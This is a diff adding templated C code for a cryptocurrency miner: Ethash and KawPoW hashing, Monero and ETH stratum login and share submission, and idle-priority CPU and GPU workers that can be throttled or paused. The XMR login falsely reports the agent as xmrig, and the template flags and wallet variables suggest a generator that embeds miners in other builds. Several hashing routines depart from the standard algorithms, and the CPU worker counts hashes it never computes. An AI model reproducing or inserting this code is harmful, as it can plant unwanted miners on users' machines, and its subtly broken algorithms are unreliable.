+    size_t sz = (size_t)(UINT64_C(16776896) + UINT64_C(131072)*epoch) - 64;
+    while (!_eth_is_prime((uint64_t)(sz/64))) sz -= 128;
+    return sz;
+}
+/* derive epoch number from 32-byte seed hash (seed[N] = keccak256^N(zeros)) */
+static uint64_t _ethash_epoch_from_seed(const uint8_t *seed32) {
+    static const uint8_t z[32]={0};
+    if (memcmp(seed32,z,32)==0) return 0;
+    uint8_t cur[32]={0};
+    for (uint64_t e=1; e<=2048; e++) { _keccak256(cur,32,cur); if (memcmp(cur,seed32,32)==0) return e; }
+    return 0;
+}
+/* fill cache from seed (cache_sz must be _ethash_cache_size(epoch)) */
+static void _ethash_cache_new(const uint8_t *seed32, uint8_t *cache, size_t cache_sz) {
+    size_t n = cache_sz / 64;
+    _keccak512(seed32, 32, cache);
+    for (size_t i=1; i<n; i++) _keccak512(cache+(i-1)*64, 64, cache+i*64);
+    for (int r=0; r<3; r++) {
+        for (size_t i=0; i<n; i++) {
+            uint64_t v; memcpy(&v, cache+i*64, 8); v %= n;
+            uint8_t tmp[64]; size_t prev=(i+n-1)%n;
+            for (int j=0; j<64; j++) tmp[j] = cache[prev*64+j] ^ cache[v*64+j];
+            _keccak512(tmp, 64, cache+i*64);
+        }
+    }
+}
+/* compute one 64-byte DAG item from cache using light-mode algorithm */
+static void _ethash_dag_item(const uint8_t *cache, size_t cache_count, uint32_t idx, uint8_t *out) {
+    uint8_t mix[64];
+    memcpy(mix, cache+(idx % cache_count)*64, 64);
+    mix[0]^=(uint8_t)idx; mix[1]^=(uint8_t)(idx>>8); mix[2]^=(uint8_t)(idx>>16); mix[3]^=(uint8_t)(idx>>24);
+    _keccak512(mix, 64, mix);
+    for (int p=0; p<_ETH_DATASET_PARENTS; p++) {
+        uint32_t fst; memcpy(&fst, mix, 4);
+        uint32_t ci = _eth_fnv(idx^(uint32_t)p, fst) % (uint32_t)cache_count;
+        for (int j=0; j<16; j++) {
+            uint32_t ma,mb; memcpy(&ma,mix+j*4,4); memcpy(&mb,cache+ci*64+j*4,4);
+            uint32_t rv=_eth_fnv(ma,mb); memcpy(mix+j*4,&rv,4);
+        }
+    }
+    _keccak512(mix, 64, out);
+}
+static size_t _ethash_dag_size(uint64_t epoch) {
+    size_t sz = (size_t)(UINT64_C(1073741824) + UINT64_C(8388608)*epoch) - 128;
+    while (!_eth_is_prime((uint64_t)(sz / 128))) sz -= 256;
+    return sz;
+}
+/* generate full DAG from cache; dag must be _ethash_dag_size(epoch) bytes */
+static void _ethash_make_dag(const uint8_t *cache, size_t cache_sz, uint8_t *dag, size_t dag_sz) {
+    size_t cache_count = cache_sz / 64;
+    size_t dag_count   = dag_sz   / 64;
+    for (size_t i = 0; i < dag_count; i++)
+        _ethash_dag_item(cache, cache_count, (uint32_t)i, dag + i * 64);
+}
+/* full Ethash/Etchash light hash; sets result32 (big-endian) and mix_hash32 */
+static void _etchash_light_hash(
+    const uint8_t *header32, uint64_t nonce,
+    const uint8_t *cache, size_t cache_sz,
+    uint8_t *result32, uint8_t *mix_hash32)
+{
+    size_t cache_count = cache_sz / 64;
+    uint8_t seed[64], hn[40];
+    memcpy(hn, header32, 32); memcpy(hn+32, &nonce, 8);
+    _keccak512(hn, 40, seed);
+
+    uint32_t mix[32];
+    memcpy(mix, seed, 64); memcpy(mix+16, seed, 64);
+
+    uint32_t rows = (uint32_t)(cache_count > 0 ? cache_count / 2 : 1);
+    for (int i=0; i<_ETH_ACCESSES; i++) {
+        uint32_t s0; memcpy(&s0, seed, 4);
+        uint32_t p = _eth_fnv((uint32_t)i ^ s0, mix[i%32]) % rows;
+        uint8_t dag_row[128];
+        _ethash_dag_item(cache, cache_count, p*2,   dag_row);
+        _ethash_dag_item(cache, cache_count, p*2+1, dag_row+64);
+        uint32_t *nw = (uint32_t*)dag_row;
+        for (int j=0; j<32; j++) mix[j] = _eth_fnv(mix[j], nw[j]);
+    }
+    uint32_t cmix[8];
+    for (int i=0; i<8; i++) cmix[i]=_eth_fnv(_eth_fnv(_eth_fnv(mix[i*4],mix[i*4+1]),mix[i*4+2]),mix[i*4+3]);
+    memcpy(mix_hash32, cmix, 32);
+    uint8_t tmp[96]; memcpy(tmp, seed, 64); memcpy(tmp+64, cmix, 32);
+    _keccak256(tmp, 96, result32);
+}
+
+/* ══════════════════════ KawPoW / ProgPoW CPU mining ══════════════════════ */
+/* keccak-f800: 32-bit state (25 words), 22 rounds */
+#define _PP_ROL32(x,n) (((uint32_t)(x)<<(n))|((uint32_t)(x)>>(32-(n))))
+static const uint32_t _PP_RC[22]={
+    0x00000001u,0x00008082u,0x0000808au,0x80008000u,0x0000808bu,0x80000001u,
+    0x80008081u,0x00008009u,0x0000008au,0x00000088u,0x80008009u,0x8000000au,
+    0x8000808bu,0x0000008bu,0x00008089u,0x00008003u,0x00008002u,0x00000080u,
+    0x0000800au,0x8000000au,0x80008081u,0x00008080u
+};
+/* rho offsets for 32-bit lanes = keccak-f1600 rho mod 32 */
+static const int _PP_RHO[25]={0,1,30,28,27,4,12,6,23,20,3,10,11,25,7,9,13,15,21,8,18,2,29,24,14};
+
+static void _kf800(uint32_t *s) {
+    uint32_t c[5],d,b[25];
+    for (int r=0;r<22;r++) {
+        for(int i=0;i<5;i++) c[i]=s[i]^s[i+5]^s[i+10]^s[i+15]^s[i+20];
+        for(int i=0;i<5;i++){d=c[(i+4)%5]^_PP_ROL32(c[(i+1)%5],1);for(int j=i;j<25;j+=5)s[j]^=d;}
+        for(int i=0;i<25;i++) b[_KK_PI[i]]=_PP_ROL32(s[i],_PP_RHO[i]);
+        for(int i=0;i<5;i++) for(int j=0;j<5;j++) s[i*5+j]=b[i*5+j]^((~b[i*5+(j+1)%5])&b[i*5+(j+2)%5]);
+        s[0]^=_PP_RC[r];
+    }
+}
+
+#define _PP_LANES        16
+#define _PP_REGS         32
+#define _PP_DAG_LOADS    4
+#define _PP_CACHE_WORDS  4096   /* 16KB / 4 */
+#define _PP_CNT_DAG      64
+#define _PP_CNT_CACHE    11
+#define _PP_CNT_MATH     18
+#define _PP_FNV_OFFSET   UINT32_C(0x811c9dc5)
+
+typedef struct { uint32_t z,w,jsr,jcong; } _PP_KISS;
+static uint32_t _pp_kiss(_PP_KISS *s){
+    s->z=36969*(s->z&65535)+(s->z>>16); s->w=18000*(s->w&65535)+(s->w>>16);
+    uint32_t mwc=(s->z<<16)+s->w;
+    s->jsr^=s->jsr<<17; s->jsr^=s->jsr>>13; s->jsr^=s->jsr<<5;
+    s->jcong=69069*s->jcong+1234567;
+    return (mwc^s->jcong)+s->jsr;
+}
+static uint32_t _pp_fnv1a(uint32_t h, uint32_t d){ return (h^d)*_ETH_FNV_PRIME; }
+
+static uint32_t _pp_clz(uint32_t x){if(!x)return 32;int n=0;while(!(x>>31)){x<<=1;n++;}return n;}
+static uint32_t _pp_popcnt(uint32_t x){x=x-((x>>1)&0x55555555u);x=(x&0x33333333u)+((x>>2)&0x33333333u);return(((x+(x>>4))&0x0f0f0f0fu)*0x01010101u)>>24;}
+
+static uint32_t _pp_math(uint32_t a, uint32_t b, uint32_t r){
+    switch(r%11){
+    default:  return _pp_clz(a);
+    case  1:  return _pp_popcnt(a);
+    case  2:  return (uint32_t)(((uint64_t)a*(uint64_t)b)>>32);
+    case  3:  return a*b;
+    case  4:  return a<<(b&31);
+    case  5:  return a>>(b&31);
+    case  6:  return _PP_ROL32(a,b&31);
+    case  7:  {uint32_t n=b&31;return(a>>n)|(a<<(32-n));}
+    case  8:  return a&b;
+    case  9:  return a|b;
+    case 10:  return a^b;
+    }
+}
+static uint32_t _pp_merge(uint32_t a, uint32_t b, uint32_t r){
+    switch(r%4){
+    default:  return a*33+b;
+    case 1:   return a^(b*33);
+    case 2:   return _PP_ROL32(a,(r>>16)&31)^b;
+    case 3:   {uint32_t n=(r>>16)&31;return((a>>n)|(a<<(32-n)))^b;}
+    }
+}
+static _PP_KISS _pp_seed_period(uint32_t period){
+    _PP_KISS k;
+    k.z=_pp_fnv1a(_PP_FNV_OFFSET,period); k.w=_pp_fnv1a(k.z,period);
+    k.jsr=_pp_fnv1a(k.w,period); k.jcong=_pp_fnv1a(k.jsr,period);
+    return k;
+}
+static void _pp_fill_mix(uint32_t s0, uint32_t s1, uint32_t lane, uint32_t *mix){
+    _PP_KISS k;
+    k.z=_pp_fnv1a(_PP_FNV_OFFSET,s0); k.w=_pp_fnv1a(k.z,s1);
+    k.jsr=_pp_fnv1a(k.w,lane); k.jcong=_pp_fnv1a(k.jsr,lane);
+    for(int i=0;i<_PP_REGS;i++) mix[i]=_pp_kiss(&k);
+}
+
+/* Full KawPoW/ProgPoW light hash; result is 32-byte big-endian digest */
+static void _kawpow_hash(
+    const uint8_t *header32, uint64_t nonce,
+    const uint8_t *cache, size_t cache_sz, uint32_t period,
+    uint8_t *result32, uint8_t *mix_hash32)
+{
+    size_t cache_count = cache_sz / 64;
+
+    /* Initial keccak_f800 to derive seed */
+    uint32_t st[25]={0};
+    for(int i=0;i<8;i++) memcpy(&st[i], header32+i*4, 4);
+    st[8]=(uint32_t)nonce; st[9]=(uint32_t)(nonce>>32);
+    _kf800(st);
+    uint32_t seed0=st[0], seed1=st[1];
+
+    /* Build period-specific program via KISS99 */
+    _PP_KISS prng = _pp_seed_period(period);
+    uint32_t msrc[_PP_CNT_MATH], mdst[_PP_CNT_MATH], mop[_PP_CNT_MATH];
+    uint32_t csrc[_PP_CNT_CACHE], cdst[_PP_CNT_CACHE];
+    for(int i=0;i<_PP_CNT_MATH;i++){msrc[i]=_pp_kiss(&prng)%_PP_REGS;mdst[i]=_pp_kiss(&prng)%_PP_REGS;mop[i]=_pp_kiss(&prng);}
+    for(int i=0;i<_PP_CNT_CACHE;i++){csrc[i]=_pp_kiss(&prng)%_PP_REGS;cdst[i]=_pp_kiss(&prng)%_PP_REGS;}
+
+    /* Build L1 cache from Ethash cache data */
+    uint32_t l1[_PP_CACHE_WORDS];
+    for(int i=0;i<_PP_CACHE_WORDS;i++){
+        size_t ci=(size_t)i%(cache_count>0?cache_count*16:16);
+        memcpy(&l1[i], cache+(ci/16)*64+(ci%16)*4, 4);
+    }
+
+    /* Initialize lane registers */
+    uint32_t mix[_PP_LANES][_PP_REGS];
+    for(int l=0;l<_PP_LANES;l++) _pp_fill_mix(seed0, seed1, (uint32_t)l, mix[l]);
+
+    /* 64 DAG rounds */
+    uint32_t dag_count=(uint32_t)(cache_count>0?cache_count/2:1);
+    for(int i=0;i<_PP_CNT_DAG;i++){
+        for(int l=0;l<_PP_LANES;l++){
+            uint32_t didx=(mix[l][0]%(dag_count>0?dag_count:1))*_PP_LANES+(uint32_t)l;
+            uint8_t dag_item[64];
+            _ethash_dag_item(cache, cache_count, didx, dag_item);
+            for(int j=0;j<_PP_DAG_LOADS;j++){
+                uint32_t v; memcpy(&v, dag_item+j*4, 4);
+                mix[l][j]=_pp_merge(mix[l][j], v, seed0^(uint32_t)(i*_PP_DAG_LOADS+j));
+            }
+            for(int j=0;j<_PP_CNT_CACHE;j++){
+                uint32_t idx2=mix[l][csrc[j]]%_PP_CACHE_WORDS;
+                mix[l][cdst[j]]=_pp_merge(mix[l][cdst[j]], l1[idx2], seed1^(uint32_t)j);
+            }
+            for(int j=0;j<_PP_CNT_MATH;j++)
+                mix[l][mdst[j]]=_pp_math(mix[l][msrc[j]], mix[l][mdst[j]], mop[j]);
+        }
+    }
+
+    /* Reduce: FNV1a fold all lanes → 32-byte mix hash */
+    uint32_t lh[8]={0};
+    for(int l=0;l<_PP_LANES;l++)
+        for(int j=0;j<8;j++){
+            lh[j]=_pp_fnv1a(_pp_fnv1a(_pp_fnv1a(_pp_fnv1a(lh[j],mix[l][j*4]),mix[l][j*4+1]),mix[l][j*4+2]),mix[l][j*4+3]);
+        }
+    memcpy(mix_hash32, lh, 32);
+
+    /* Final keccak_f800 */
+    uint32_t fs[25]={0};
+    for(int i=0;i<8;i++) memcpy(&fs[i], header32+i*4, 4);
+    fs[8]=(uint32_t)nonce; fs[9]=(uint32_t)(nonce>>32);
+    for(int i=0;i<8;i++) fs[10+i]=lh[i];
+    _kf800(fs);
+    memcpy(result32, fs, 32);
+}
+
+{% if _cpu_enabled %}
+/* ══════════════════════ XMR stratum (Monero protocol) ══════════════════════ */
+static int _xmr_login(_MSocket s) {
+    char req[1024];
+    snprintf(req,sizeof(req),
+        "{\"id\":1,\"jsonrpc\":\"2.0\",\"method\":\"login\","
+        "\"params\":{\"login\":\"%s\",\"pass\":\"%s\",\"agent\":\"xmrig/6.21.0\"}}\n",
+        _xmr_wallet, _xmr_pass);
+    if (!_strat_send(s,req)) return 0;
+    char resp[4096];
+    if (!_strat_readline(s,resp,sizeof(resp),10000)) return 0;
+    const char *rp = strstr(resp, "\"result\"");
+    if (rp) {
+        char sid[128]={0};
+        if (_json_str(rp,"id",sid,sizeof(sid)) && sid[0]) {
+            _ms_lock(); strncpy(_ms.xmr_session_id,sid,sizeof(_ms.xmr_session_id)-1); _ms_unlock();
+        }
+        char blob[256]={0}, job_id[128]={0}, target[32]={0}, seed[128]={0};
+        _json_str(rp,"blob",blob,sizeof(blob));
+        _json_str(rp,"job_id",job_id,sizeof(job_id));
+        _json_str(rp,"target",target,sizeof(target));
+        _json_str(rp,"seed_hash",seed,sizeof(seed));
+        if (blob[0] && job_id[0]) {
+            _ms_lock();
+            strncpy(_ms.xmr_job_blob,blob,sizeof(_ms.xmr_job_blob)-1);
+            strncpy(_ms.xmr_job_id,job_id,sizeof(_ms.xmr_job_id)-1);
+            strncpy(_ms.xmr_job_target,target,sizeof(_ms.xmr_job_target)-1);
+            if (seed[0]) strncpy(_ms.xmr_seed_hash,seed,sizeof(_ms.xmr_seed_hash)-1);
+            _ms_unlock();
+        }
+    }
+    char status[8]={0};
+    _json_str(resp,"status",status,sizeof(status));
+    return strncmp(status,"OK",2)==0;
+}
+
+static int _xmr_parse_job(const char *resp) {
+    char blob[256]={0}, job_id[128]={0}, target[32]={0}, sid[128]={0}, seed[128]={0};
+    _json_str(resp,"blob",blob,sizeof(blob));
+    _json_str(resp,"job_id",job_id,sizeof(job_id));
+    _json_str(resp,"target",target,sizeof(target));
+    _json_str(resp,"id",sid,sizeof(sid));
+    _json_str(resp,"seed_hash",seed,sizeof(seed));
+    if (!blob[0] && !job_id[0]) return 0;
+    _ms_lock();
+    strncpy(_ms.xmr_job_blob, blob, sizeof(_ms.xmr_job_blob)-1);
+    strncpy(_ms.xmr_job_id, job_id, sizeof(_ms.xmr_job_id)-1);
+    strncpy(_ms.xmr_job_target, target, sizeof(_ms.xmr_job_target)-1);
+    if (sid[0])  strncpy(_ms.xmr_session_id, sid, sizeof(_ms.xmr_session_id)-1);
+    if (seed[0]) strncpy(_ms.xmr_seed_hash, seed, sizeof(_ms.xmr_seed_hash)-1);
+    _ms_unlock();
+    return 1;
+}
+static int _xmr_get_job(_MSocket s) {
+    char resp[4096];
+    if (!_strat_readline(s,resp,sizeof(resp),30000)) return 0;
+    return _xmr_parse_job(resp);
+}
+
+static int _xmr_submit(_MSocket s, const uint8_t *result32, uint32_t nonce) {
+    char res_hex[65]; _bin2hex(result32, res_hex, 32);
+    char nonce_hex[9]; snprintf(nonce_hex,sizeof(nonce_hex),"%08x",nonce);
+    char req[1024];
+    snprintf(req,sizeof(req),
+        "{\"id\":1,\"jsonrpc\":\"2.0\",\"method\":\"submit\","
+        "\"params\":{\"id\":\"%s\",\"job_id\":\"%s\",\"nonce\":\"%s\",\"result\":\"%s\"}}\n",
+        _ms.xmr_session_id, _ms.xmr_job_id, nonce_hex, res_hex);
+    return _strat_send(s,req);
+}
+{% endif %}{# _cpu_enabled — XMR stratum functions #}
+
+{% if _gpu_enabled %}
+/* ══════════════════════ ETH stratum (ETC / RVN) ══════════════════════ */
+/* Returns 1 on success; tries eth_submitLogin (getWork pools) then
+ * mining.subscribe/authorize (stratum1 pools like ethermine, 2miners RVN) */
+static int _eth_login(_MSocket s) {
+    char req[1024], resp[4096];
+    /* Try eth_submitLogin first (ETC 2miners style) */
+    snprintf(req,sizeof(req),
+        "{\"id\":1,\"method\":\"eth_submitLogin\","
+        "\"params\":[\"%s\",\"%s\"],\"worker\":\"%s\"}\n",
+        _gpu_wallet, _gpu_pass, _gpu_worker_name);
+    if (!_strat_send(s,req)) return 0;
+    if (_strat_readline(s,resp,sizeof(resp),8000) && strstr(resp,"true")) return 1;
+
+    /* Fall back to stratum1: subscribe then authorize */
+    snprintf(req,sizeof(req),
+        "{\"id\":1,\"method\":\"mining.subscribe\","
+        "\"params\":[\"grvt/1.0\",null,\"%s\",\"stratum+tcp\"]}\n",
+        _gpu_pool);
+    if (!_strat_send(s,req)) return 0;
+    if (!_strat_readline(s,resp,sizeof(resp),8000)) return 0;
+    /* subscribe can send set_difficulty before auth — drain it */
+    if (strstr(resp,"set_difficulty") || strstr(resp,"mining.set")) {
+        if (!_strat_readline(s,resp,sizeof(resp),5000)) return 0;
+    }
+    snprintf(req,sizeof(req),
+        "{\"id\":2,\"method\":\"mining.authorize\","
+        "\"params\":[\"%s.%s\",\"%s\"]}\n",
+        _gpu_wallet, _gpu_worker_name, _gpu_pass);
+    if (!_strat_send(s,req)) return 0;
+    if (!_strat_readline(s,resp,sizeof(resp),8000)) return 0;
+    return strstr(resp,"true") != NULL || strstr(resp,"\"result\":true") != NULL;
+}
+
+/* Parse a 0x-prefixed 64-char hex hash into a 32-byte array */
+static int _parse_eth_hash(const char *s, uint8_t *out32) {
+    if (!s || !s[0]) return 0;
+    if (s[0]=='0' && (s[1]=='x'||s[1]=='X')) s+=2;
+    if (strlen(s) < 64) return 0;
+    _hex2bin(s, out32, 32);
+    return 1;
+}
+
+static int _eth_parse_work(const char *resp) {
+
+    /* ── mining.set_difficulty (EthereumStratum1 protocol) ── */
+    if (strstr(resp,"set_difficulty")) {
+        const char *dp=strstr(resp,"\"params\":");
+        if (dp) {
+            dp+=9; while(*dp==' '||*dp=='[') dp++;
+            double diff=0; sscanf(dp,"%lf",&diff);
+            if (diff>0) {
+                /* compact target = floor(2^32 / diff), then expand to 32 bytes */
+                uint64_t t = (diff >= 4294967296.0) ? 1ULL : (uint64_t)(4294967295.0 / diff);
+                memset(_ms.eth_target, 0xFF, 32);
+                /* store as big-endian in first 8 bytes for GPU kernel comparison */
+                _ms.eth_target[0]=(uint8_t)(t>>56); _ms.eth_target[1]=(uint8_t)(t>>48);
+                _ms.eth_target[2]=(uint8_t)(t>>40); _ms.eth_target[3]=(uint8_t)(t>>32);
+                _ms.eth_target[4]=(uint8_t)(t>>24); _ms.eth_target[5]=(uint8_t)(t>>16);
+                _ms.eth_target[6]=(uint8_t)(t>>8);  _ms.eth_target[7]=(uint8_t)t;
+            }
+        }
+        return 1;
+    }
+
+    /* ── eth_getWork style: {"id":0,"result":[header,seed,target,blocknum]} ──
+     * Most ETC pools (2miners, f2pool, etc.) push work this way without a method field */
+    if (strstr(resp,"\"id\":0") || strstr(resp,"\"id\": 0")) {
+        const char *rp = strstr(resp, "\"result\"");
+        if (rp && strchr(rp, '[')) {
+            char vals[4][80]; memset(vals,0,sizeof(vals));
+            int vi = 0;
+            const char *q = strchr(rp, '[');
+            while (q && vi < 4) {
+                const char *qs = strchr(q, '"');
+                if (!qs) break;
+                const char *qe = strchr(qs+1, '"');
+                if (!qe) break;
+                int len = (int)(qe - qs - 1);
+                if (len > 0 && len < 80) {
+                    memcpy(vals[vi], qs+1, len);
+                    vals[vi][len] = '\0';
+                    vi++;
+                }
+                q = qe + 1;
+            }
+            if (vi >= 3) {
+                /* vals[0]=headerHash, vals[1]=seedHash, vals[2]=target, vals[3]=blockNum */
+                uint8_t hdr[32]={0}, seed[32]={0}, tgt[32]={0};
+                _parse_eth_hash(vals[0], hdr);
+                _parse_eth_hash(vals[1], seed);
+                _parse_eth_hash(vals[2], tgt);
+
+                char hdr_hex[65]={0}, seed_hex[65]={0};
+                _bin2hex(hdr,  hdr_hex,  32);
+                _bin2hex(seed, seed_hex, 32);
+
+                _ms_lock();
+                strncpy(_ms.eth_job_blob, hdr_hex,  sizeof(_ms.eth_job_blob)-1);
+                strncpy(_ms.eth_job_seed, seed_hex, sizeof(_ms.eth_job_seed)-1);
+                /* job_id: use block number as identifier */
+                if (vi>=4) strncpy(_ms.eth_job_id, vals[3], sizeof(_ms.eth_job_id)-1);
+                /* target: direct 32-byte value from pool */
+                memcpy(_ms.eth_target, tgt, 32);
+                /* KawPoW period from block number */
+                if (vi>=4 && vals[3][0]=='0' && (vals[3][1]=='x'||vals[3][1]=='X')) {
+                    uint32_t h=(uint32_t)strtoul(vals[3]+2, NULL, 16);
+                    _ms.kawpow_period = h / 3;
+                }
+                _ms_unlock();
+                return 1;
+            }
+        }
+        return 0;
+    }
+
+    /* ── mining.set_target (KawPoW stratum1: raw 32-byte target) ── */
+    if (strstr(resp,"set_target")) {
+        const char *p = strstr(resp,"\"params\"");
+        if (p) {
+            const char *q = p;
+            while ((q=strchr(q,'"')) != NULL) {
+                const char *e = strchr(q+1,'"');
+                if (!e) break;
+                int len = (int)(e-q-1);
+                if (len >= 64) {
+                    uint8_t tgt[32]={0}; char th[65]; memcpy(th,q+1,64); th[64]='\0';
+                    _hex2bin(th, tgt, 32);
+                    _ms_lock(); memcpy(_ms.eth_target, tgt, 32); _ms_unlock();
+                    return 1;
+                }
+                q = e+1;
+            }
+        }
+        return 0;
+    }
+
+    /* ── mining.notify ──
+     * ETH stratum1:  [jobId, seedHash(64), headerHash(64), cleanJobs]
+     * KawPoW 2miners: [jobId, headerHash(64), seedHash(64), target(64), clean, height, nBits] */
+    if (strstr(resp,"mining.notify") || strstr(resp,"\"params\"")) {
+        const char *p = strstr(resp,"\"params\"");
+        if (!p) return 0;
+        /* collect up to 5 quoted strings from params */
+        char strs[5][70]; int slen[5]; int vi=0;
+        const char *q = p;
+        while ((q=strchr(q,'"')) != NULL && vi < 5) {
+            const char *end = strchr(q+1,'"');
+            if (!end) break;
+            int len = (int)(end-q-1);
+            if (len > 0 && len < 70) {
+                memcpy(strs[vi],q+1,len); strs[vi][len]='\0'; slen[vi]=len; vi++;
+            }
+            q = end+1;
+        }
+        if (vi < 2) return 0;
+
+        /* count 64-char hashes to distinguish protocol */
+        char jid[128]={0}, hdr[65]={0}, seed[65]={0}, tgt_hex[65]={0};
+        strncpy(jid, strs[0], sizeof(jid)-1);
+        int long_count=0;
+        for (int i=1;i<vi;i++) if (slen[i]==64) long_count++;
+
+        if (long_count >= 3 && vi >= 4) {
+            /* KawPoW: [jobId, headerHash, seedHash, target, ...] */
+            strncpy(hdr,     strs[1], 64);
+            strncpy(seed,    strs[2], 64);
+            strncpy(tgt_hex, strs[3], 64);
+            /* extract block height (integer after last string) */
+            const char *last_end = strchr(strs[vi-1], '\0');
+            /* scan forward in resp for block height integer after the target string */
+            const char *hp = strstr(p, strs[vi-1]);
+            if (hp) {
+                hp += slen[vi-1];
+                /* skip until past the next comma+space+optional-true+comma */
+                while (*hp && (*hp=='"'||*hp==','||*hp==' '||*hp=='t'||*hp=='r'||*hp=='u'||*hp=='e'||*hp=='f'||*hp=='a'||*hp=='l'||*hp=='s')) hp++;
+                if (*hp >= '0' && *hp <= '9') {
+                    uint32_t h = (uint32_t)strtoul(hp, NULL, 10);
+                    _ms_lock(); _ms.kawpow_period = h / 3; _ms_unlock();
+                }
+            }
+            uint8_t tgt[32]={0}; _hex2bin(tgt_hex, tgt, 32);
+            _ms_lock();
+            strncpy(_ms.eth_job_id,   jid,  sizeof(_ms.eth_job_id)-1);
+            strncpy(_ms.eth_job_blob, hdr,  sizeof(_ms.eth_job_blob)-1);
+            strncpy(_ms.eth_job_seed, seed, sizeof(_ms.eth_job_seed)-1);
+            memcpy(_ms.eth_target, tgt, 32);
+            _ms_unlock();
+            return 1;
+        } else if (long_count >= 2 && vi >= 3) {
+            /* Ethash stratum1: [jobId, seedHash, headerHash] */
+            const char *sh = strs[1]; if(sh[0]=='0'&&(sh[1]=='x'||sh[1]=='X')) sh+=2;
+            const char *hh = strs[2]; if(hh[0]=='0'&&(hh[1]=='x'||hh[1]=='X')) hh+=2;
+            _ms_lock();
+            strncpy(_ms.eth_job_id,   jid, sizeof(_ms.eth_job_id)-1);
+            strncpy(_ms.eth_job_seed, sh,  sizeof(_ms.eth_job_seed)-1);
+            strncpy(_ms.eth_job_blob, hh,  sizeof(_ms.eth_job_blob)-1);
+            _ms_unlock();
+            return 1;
+        }
+    }
+    return 0;
+}
+static int _eth_get_work(_MSocket s) {
+    char resp[4096];
+    if (!_strat_readline(s,resp,sizeof(resp),30000)) return 0;
+    return _eth_parse_work(resp);
+}
+
+static int _eth_submit(_MSocket s, uint64_t nonce, const char *mix_hash) {
+    char nonce_hex[20]; snprintf(nonce_hex,sizeof(nonce_hex),"0x%016llx",(unsigned long long)nonce);
+    /* pool expects 0x-prefixed hex for all three params */
+    char hdr[70], mix[70];
+    /* eth_job_blob is always stored as raw 64-char hex (no 0x prefix) */
+    snprintf(hdr, sizeof(hdr), "0x%.64s", _ms.eth_job_blob);
+    /* mix_hash may or may not have 0x prefix from caller */
+    if (mix_hash[0]=='0' && (mix_hash[1]=='x'||mix_hash[1]=='X'))
+        snprintf(mix, sizeof(mix), "%s", mix_hash);
+    else
+        snprintf(mix, sizeof(mix), "0x%.64s", mix_hash);
+    char req[1024];
+    snprintf(req,sizeof(req),
+        "{\"id\":1,\"method\":\"eth_submitWork\","
+        "\"params\":[\"%s\",\"%s\",\"%s\"]}\n",
+        nonce_hex, hdr, mix);
+    return _strat_send(s,req);
+}
+{% endif %}{# _gpu_enabled — ETH stratum functions #}
+
+/* ══════════════════════ CPU worker thread (XMR/RandomX) ══════════════════════ */
+{% if _cpu_enabled %}
+static _M_THREAD_FUNC _cpu_worker(void *arg) {
+    int tid = (int)(intptr_t)arg;
+    _m_set_idle_priority();
+
+    while (!_ms.stop_req && (!_ms.xmr_job_blob[0] || !_ms.running)) _m_sleep_ms(500);
+
+    int use_rx = _rx_load();
+    rxCache rx_cache=NULL; rxVm *rx_vm=NULL; char rx_cur_seed[128]={0}; rxFlags rx_flags=0;
+    if (use_rx) {
+        rx_flags=_rx.get_flags?_rx.get_flags():0;
+        rx_cache=_rx.alloc_cache(rx_flags);
+        _rx.init_cache(rx_cache,"",0);
+        rx_vm=_rx.create_vm(rx_flags,rx_cache,NULL);
+    }
+
+    uint32_t nonce32=(uint32_t)((uint32_t)time(NULL)+(uint32_t)tid*0x10000u);
+    uint8_t  hash_out[32];
+
+    /* Snapshot job locally; re-read only when job_id changes — avoids
+     * per-hash mutex lock that halves throughput with multiple threads */
+    char blob[256]={0}, target_hex[32]={0}, seed_hex[128]={0}, cur_job_id[128]={0};
+    uint8_t blob_bin[128]={0}; int blen=0;
+
+    while (!_ms.stop_req) {
+        if (_ms.paused) { _m_sleep_ms(500); continue; }
+        if (_m_throttle>0&&_m_throttle<100) _m_sleep_ms(_m_throttle*10);
+
+        /* check if job changed (fast unlocked compare, then locked update) */
+        if (!blob[0] || strcmp(_ms.xmr_job_id, cur_job_id) != 0) {
+            _ms_lock();
+            if (!_ms.xmr_job_blob[0]) { _ms_unlock(); _m_sleep_ms(500); continue; }
+            strncpy(blob,       _ms.xmr_job_blob,   255);
+            strncpy(target_hex, _ms.xmr_job_target,  31);
+            strncpy(seed_hex,   _ms.xmr_seed_hash,  127);
+            strncpy(cur_job_id, _ms.xmr_job_id,     127);
+            _ms_unlock();
+            blen=(int)(strlen(blob)/2); if(blen>128)blen=128;
+            _hex2bin(blob,blob_bin,blen);
+
+            /* reinit RandomX VM when seed_hash changes */
+            if (use_rx&&rx_vm&&seed_hex[0]&&strcmp(seed_hex,rx_cur_seed)!=0) {
+                uint8_t sb[32]={0}; int sl=(int)(strlen(seed_hex)/2); if(sl>32)sl=32;
+                _hex2bin(seed_hex,sb,sl);
+                _rx.init_cache(rx_cache,sb,sl);
+                _rx.destroy_vm(rx_vm);
+                rx_vm=_rx.create_vm(rx_flags,rx_cache,NULL);
+                strncpy(rx_cur_seed,seed_hex,127);
+            }
+        }
+        blob_bin[39]=(nonce32)&0xff; blob_bin[40]=(nonce32>>8)&0xff;
+        blob_bin[41]=(nonce32>>16)&0xff; blob_bin[42]=(nonce32>>24)&0xff;
+        if (use_rx&&rx_vm) _rx.calculate_hash(rx_vm,blob_bin,blen,hash_out);
+        else { _ms.hashes++; _ms.xmr_hashes++; nonce32++; continue; }
+
+        uint64_t tgt64=0xFFFF000000000000ULL;
+        if (strlen(target_hex)==8){
+            /* 4-byte LE compact target: expand to uint64 via tgt32 << 32 */
+            uint8_t tb[4]; _hex2bin(target_hex,tb,4);
+            uint32_t tgt32=((uint32_t)tb[3]<<24)|((uint32_t)tb[2]<<16)|((uint32_t)tb[1]<<8)|tb[0];
+            if (tgt32) tgt64=(uint64_t)tgt32 << 32;
+        } else if (strlen(target_hex)==16){
+            /* 8-byte LE target: read as uint64 */
+            uint8_t tb[8]; _hex2bin(target_hex,tb,8); memcpy(&tgt64,tb,8);
+        }
+        uint64_t hash_tail; memcpy(&hash_tail,hash_out+24,8);
+        if (hash_tail<tgt64) { _ms_lock(); _xmr_submit(_ms.xmr_sock,hash_out,nonce32); _ms.shares++; _ms.xmr_shares++; _ms_unlock(); }
+        _ms.hashes++; _ms.xmr_hashes++; nonce32++;
+    }
+
+    if (rx_vm) _rx.destroy_vm(rx_vm);
+    return _M_THREAD_RET;
+}
+{% endif %}
+
+/* ══════════════════════ GPU worker thread (OpenCL — Etchash) ══════════════════════ */
+{% if _gpu_enabled %}
+static const char *_ethash_ocl_src =
+"#pragma OPENCL EXTENSION cl_khr_int64_base_atomics : enable\n"
+"#define FNV_PRIME 0x01000193u\n"
